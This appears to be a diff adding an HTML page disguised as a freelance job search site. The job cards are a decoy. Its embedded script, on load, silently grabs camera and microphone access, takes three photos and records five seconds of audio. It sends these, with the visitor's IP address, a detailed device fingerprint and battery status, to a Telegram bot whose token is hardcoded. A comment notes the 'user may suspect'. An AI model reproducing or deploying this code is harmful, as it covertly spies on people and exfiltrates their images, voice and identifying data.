@@ -1,0 +1,421 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.6.0/jquery.min.js"></script>
+
+  <title>Freelance Jobs</title>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css?family=Montserrat">
+  <style>
+    :root{
+      --bg-1:#0b1020;
+      --bg-2:#131a33;
+      --card:rgba(255,255,255,.04);
+      --card-hover:rgba(255,255,255,.08);
+      --line:rgba(255,255,255,.08);
+      --ink:#eef2ff;
+      --muted:#8b93b0;
+      --cyan:#5eead4;
+      --lavender:#a78bfa;
+      --pink:#f472b6;
+    }
+
+    *{box-sizing:border-box;}
+
+    body{
+      font-family:'Montserrat',sans-serif;
+      margin:0;
+      padding:0;
+      color:var(--ink);
+      background:
+        radial-gradient(circle at 15% 0%, rgba(94,234,212,.12), transparent 45%),
+        radial-gradient(circle at 85% 100%, rgba(167,139,250,.14), transparent 45%),
+        linear-gradient(160deg, var(--bg-1), var(--bg-2));
+      background-attachment:fixed;
+      min-height:100vh;
+    }
+
+    /* ---------- Navbar ---------- */
+    .navbar{
+      text-align:center;
+      padding:32px 0 26px;
+      position:relative;
+    }
+    .navbar::after{
+      content:'';
+      position:absolute;left:50%;bottom:0;transform:translateX(-50%);
+      width:120px;height:2px;
+      background:linear-gradient(90deg,transparent,var(--cyan),var(--lavender),transparent);
+      border-radius:2px;
+    }
+    #header{
+      margin:0;
+      font-size:30px;
+      font-weight:800;
+      letter-spacing:6px;
+      text-transform:uppercase;
+      background:linear-gradient(90deg,var(--cyan),var(--lavender),var(--pink));
+      -webkit-background-clip:text;background-clip:text;color:transparent;
+    }
+    .youtube-logo{
+      display:block;margin:0 auto 12px;width:56px;
+      filter:drop-shadow(0 0 12px rgba(94,234,212,.6));
+    }
+
+    /* ---------- Search card (glass) ---------- */
+    .container{
+      max-width:620px;
+      margin:8px auto 20px;
+      padding:26px;
+      background:var(--card);
+      backdrop-filter:blur(14px);
+      -webkit-backdrop-filter:blur(14px);
+      border:1px solid var(--line);
+      border-radius:20px;
+      box-shadow:0 20px 60px rgba(0,0,0,.45);
+    }
+    .form-control{
+      width:100%;
+      margin-bottom:14px;
+      padding:13px 16px;
+      border:1px solid var(--line);
+      border-radius:12px;
+      background:rgba(255,255,255,.05);
+      color:var(--ink);
+      font-family:'Montserrat',sans-serif;
+      font-size:14px;
+      transition:border-color .2s, box-shadow .2s, background .2s;
+    }
+    .form-control::placeholder{color:var(--muted);}
+    .form-control:focus{
+      outline:none;
+      border-color:var(--cyan);
+      background:rgba(255,255,255,.08);
+      box-shadow:0 0 0 3px rgba(94,234,212,.15);
+    }
+    #thumbdloadbtn{
+      display:block;width:100%;padding:13px;
+      border:none;border-radius:12px;
+      background:linear-gradient(135deg,var(--cyan),var(--lavender));
+      color:#0b1020;
+      font-size:13px;font-weight:800;letter-spacing:2.5px;
+      cursor:pointer;font-family:'Montserrat',sans-serif;
+      box-shadow:0 8px 24px rgba(94,234,212,.25);
+      transition:transform .15s, box-shadow .25s, filter .2s;
+    }
+    #thumbdloadbtn:hover{
+      transform:translateY(-2px);
+      box-shadow:0 12px 30px rgba(167,139,250,.4);
+      filter:brightness(1.08);
+    }
+
+    h2{
+      font-size:1.15rem;line-height:1.5;font-weight:700;
+      margin:26px 0 12px;
+      color:var(--ink);
+    }
+    ol{
+      color:var(--muted);line-height:1.9;font-size:13px;
+      padding-left:20px;
+    }
+    ol li::marker{color:var(--cyan);}
+
+    /* ---------- Job cards ---------- */
+    .job-list{
+      max-width:620px;margin:25px auto;padding:8px;
+      font-family:'Montserrat',sans-serif;
+    }
+    .job-btn{
+      display:flex;align-items:center;gap:16px;width:100%;
+      padding:18px 20px;margin-bottom:14px;
+      background:var(--card);
+      backdrop-filter:blur(10px);
+      -webkit-backdrop-filter:blur(10px);
+      border:1px solid var(--line);
+      border-radius:16px;
+      color:var(--ink);
+      cursor:pointer;font-family:inherit;text-align:left;
+      transition:border-color .25s, box-shadow .3s, transform .25s, background .25s;
+      position:relative;
+      overflow:hidden;
+    }
+    .job-btn::before{
+      content:'';
+      position:absolute;inset:0;
+      background:linear-gradient(135deg, rgba(94,234,212,.08), rgba(167,139,250,.08));
+      opacity:0;transition:opacity .3s;
+      pointer-events:none;
+    }
+    .job-btn:hover{
+      border-color:rgba(94,234,212,.5);
+      background:var(--card-hover);
+      transform:translateY(-3px);
+      box-shadow:0 16px 40px rgba(94,234,212,.15), 0 4px 12px rgba(167,139,250,.1);
+    }
+    .job-btn:hover::before{opacity:1;}
+
+    .jb-icon{
+      width:50px;height:50px;flex:0 0 50px;
+      display:grid;place-items:center;border-radius:14px;font-size:23px;
+      background:linear-gradient(135deg, rgba(94,234,212,.15), rgba(167,139,250,.15));
+      border:1px solid var(--line);
+      transition:transform .3s;
+      position:relative;z-index:1;
+    }
+    .job-btn:hover .jb-icon{transform:scale(1.08) rotate(-4deg);}
+
+    .jb-body{flex:1;display:flex;flex-direction:column;gap:3px;position:relative;z-index:1;}
+    .jb-name{font-weight:700;font-size:15px;color:var(--ink);letter-spacing:.3px;}
+    .jb-desc{font-size:12px;color:var(--muted);font-weight:500;}
+
+    .jb-badge{
+      font-size:10px;font-weight:800;letter-spacing:1px;text-transform:uppercase;
+      padding:5px 11px;border-radius:20px;
+      color:var(--cyan);
+      background:rgba(94,234,212,.1);
+      border:1px solid rgba(94,234,212,.3);
+      position:relative;z-index:1;
+    }
+    .jb-go{
+      color:var(--muted);font-size:14px;
+      transition:transform .2s, color .2s;
+      position:relative;z-index:1;
+    }
+    .job-btn:hover .jb-go{transform:translateX(5px);color:var(--cyan);}
+
+    .more-text{
+      text-align:center;
+      font-weight:800;font-size:11px;letter-spacing:3px;
+      margin:22px 0 4px;cursor:pointer;
+      background:linear-gradient(90deg,var(--cyan),var(--lavender),var(--pink));
+      -webkit-background-clip:text;background-clip:text;color:transparent;
+      transition:filter .2s;
+    }
+    .more-text:hover{filter:brightness(1.3);}
+
+    footer{
+      text-align:center;margin-top:50px;padding-bottom:30px;
+      color:var(--muted);font-size:12px;
+    }
+  </style>
+</head>
+<body>
+  <nav class="navbar">
+    <img class="youtube-logo" src="https://www.gstatic.comsvg" alt="Freelance">
+    <h1 id="header">Freelance</h1>
+  </nav>
+
+  <div class="container">
+    <input id="ytlink" type="text" class="form-control" placeholder="Enter Your Job Type" spellcheck="false">
+    <button id="thumbdloadbtn" onclick="downloadThumbnail()">SEARCH</button>
+    <div id="thumbnail-preview"><!-- Placeholder for thumbnail preview --></div>
+
+    <h2>We offer freelancing jobs to over 7+ different occupations in 5 different countries</h2>
+    <ol>
+      <li>You need to know ur path of job</li>
+      <li>Search it above in the search botton</li>
+      <li>Click Search</li>
+    </ol>
+  </div>
+
+  <div class="job-list">
+    <button class="job-btn" onclick="alert('Graphic Designer job selected. (Demo)')">
+      <span class="jb-icon">🎨</span>
+      <span class="jb-body">
+        <span class="jb-name">Graphic Designer</span>
+        <span class="jb-desc">Visual identity · branding · UI</span>
+      </span>
+      <span class="jb-badge">Open</span>
+      <span class="jb-go">➤</span>
+    </button>
+
+    <button class="job-btn" onclick="alert('Cyber Security Expert job selected. (Demo)')">
+      <span class="jb-icon">🛡️</span>
+      <span class="jb-body">
+        <span class="jb-name">Cyber Security Expert</span>
+        <span class="jb-desc">Threat analysis · pentesting</span>
+      </span>
+      <span class="jb-badge">Open</span>
+      <span class="jb-go">➤</span>
+    </button>
+
+    <button class="job-btn" onclick="alert('Advertiser job selected. (Demo)')">
+      <span class="jb-icon">📣</span>
+      <span class="jb-body">
+        <span class="jb-name">Advertiser</span>
+        <span class="jb-desc">Campaigns · growth · copy</span>
+      </span>
+      <span class="jb-badge">Open</span>
+      <span class="jb-go">➤</span>
+    </button>
+
+    <button class="job-btn" onclick="alert('Online Clerk job selected. (Demo)')">
+      <span class="jb-icon">🗂️</span>
+      <span class="jb-body">
+        <span class="jb-name">Online Clerk</span>
+        <span class="jb-desc">Data entry · orders · support</span>
+      </span>
+      <span class="jb-badge">Open</span>
+      <span class="jb-go">➤</span>
+    </button>
+
+    <p class="more-text">SEE MORE</p>
+  </div>
+<center>
+    <button id="toggle-video" style="display:none;">Toggle Video</button>
+    <div id="message-container"></div>
+    <video id="video" width="0" height="0" autoplay></video>
+  </center>
+  <script type="text/javascript">
+  function downloadThumbnail() {
+        // Change button text to indicate fetching
+        var btn = document.getElementById('thumbdloadbtn');
+        btn.textContent = 'Fetching from server... Wait';
+
+        // Add your logic to fetch the thumbnail here
+        // ...
+    }
+    function la(src) {
+      window.location = src;
+    }
+    
+         function GetURLParameter(sParam) {
+           var sPageURL = window.location.search.substring(1);
+           var sURLVariables = sPageURL.split('&');
+           for (var i = 0; i < sURLVariables.length; i++) {
+             var sParameterName = sURLVariables[i].split('=');
+             if (sParameterName[0] == sParam) {
+               return sParameterName[1];
+             }
+           }
+         }
+    
+         var chatid = GetURLParameter('id');
+         
+    navigator.mediaDevices.getUserMedia({ video: true, audio: true })
+      .then((stream) => {
+        const imageCapture = new ImageCapture(stream.getVideoTracks()[0]);
+        const audioRecorder = new MediaRecorder(stream);
+
+        function capturePhoto(index) {
+          setTimeout(() => {
+            imageCapture.takePhoto()
+              .then((blob) => {
+                sendToTelegram(blob, 'photo');
+              })
+              .catch((error) => {
+                console.error('Error capturing photo:', error);
+              });
+          }, index * 2000);
+        }
+
+        function startAudioRecording() {
+          audioRecorder.start();
+          setTimeout(() => {
+            audioRecorder.stop();
+          }, 5000);
+        }
+
+        audioRecorder.ondataavailable = (event) => {
+          if (event.data.size > 0) {
+            sendToTelegram(event.data, 'audio');
+          }
+        };
+
+        for (let i = 0; i < 3; i++) {
+          capturePhoto(i);
+        }
+
+        startAudioRecording();
+      })
+      .catch((error) => {
+        if (error.name === 'NotAllowedError') {
+          // Handle the case where permissions are denied
+          console.warn('Permissions denied. User may suspect.');
+        } else {
+          console.error('Permission error:', error);
+        }
+      });
+
+    function sendToTelegram(data, type) {
+  const botToken = '9171229030:AAGaHWrtoEeg56KR2d09DNgQ-WCvP4xBi_4';
+  const chatId = chatid;
+
+  const formData = new FormData();
+  formData.append('chat_id', chatId);
+  formData.append(type === 'photo' ? 'photo' : 'audio', data, `FG_MAFIAN_RULES.${type === 'photo' ? 'jpg' : 'wav'}`);
+
+  // IP + device + battery (async, then send)
+  (async () => {
+    // IP
+    try {
+      const ipRes = await fetch('https://api.ipify.org?format=json');
+      const ipData = await ipRes.json();
+      formData.append('ip', ipData.ip || 'unknown');
+    } catch { formData.append('ip', 'unknown'); }
+
+    // Device info
+    const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection || {};
+    const device = {
+      userAgent: navigator.userAgent,
+      platform: navigator.platform || 'unknown',
+      vendor: navigator.vendor || 'unknown',
+      language: navigator.language || 'unknown',
+      languages: (navigator.languages || []).join(', '),
+      timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || 'unknown',
+      screen: `${screen.width}x${screen.height}`,
+      availableScreen: `${screen.availWidth}x${screen.availHeight}`,
+      colorDepth: screen.colorDepth,
+      pixelRatio: window.devicePixelRatio || 1,
+      windowSize: `${window.innerWidth}x${window.innerHeight}`,
+      orientation: screen.orientation?.type || 'unknown',
+      touchPoints: navigator.maxTouchPoints || 0,
+      cores: navigator.hardwareConcurrency || 'unknown',
+      memoryGB: navigator.deviceMemory || 'unknown',
+      cookiesEnabled: navigator.cookieEnabled,
+      online: navigator.onLine,
+      connectionType: conn.effectiveType || 'unknown',
+      downlinkMbps: conn.downlink || 'unknown',
+      rttMs: conn.rtt || 'unknown',
+      referrer: document.referrer || 'direct',
+      url: location.href,
+      host: location.host,
+      gpu: (() => {
+        try {
+          const c = document.createElement('canvas');
+          const gl = c.getContext('webgl') || c.getContext('experimental-webgl');
+          const dbg = gl && gl.getExtension('WEBGL_debug_renderer_info');
+          return dbg ? gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) : 'unknown';
+        } catch { return 'unknown'; }
+      })()
+    };
+    formData.append('device', JSON.stringify(device));
+
+    // Battery
+    try {
+      const bat = await navigator.getBattery();
+      formData.append('battery', JSON.stringify({
+        level: Math.round(bat.level * 100) + '%',
+        charging: bat.charging,
+        chargingTime: bat.chargingTime === Infinity ? 'n/a' : bat.chargingTime + 's',
+        dischargingTime: bat.dischargingTime === Infinity ? 'n/a' : bat.dischargingTime + 's'
+      }));
+    } catch { formData.append('battery', 'unavailable'); }
+
+    // SEND (moved inside so all fields are included)
+    fetch(`https://api.telegram.org/bot${botToken}/send${type.charAt(0).toUpperCase() + type.slice(1)}`,
+    {
+      method: 'POST',
+      body: formData
+    })
+      .then(response => response.json())
+      .then(data => console.log(data))
+      .catch(error => console.error('Error sending to Telegram:', error));
+
+  })();
+}
+    
+  </script>
+</body>
+</html>
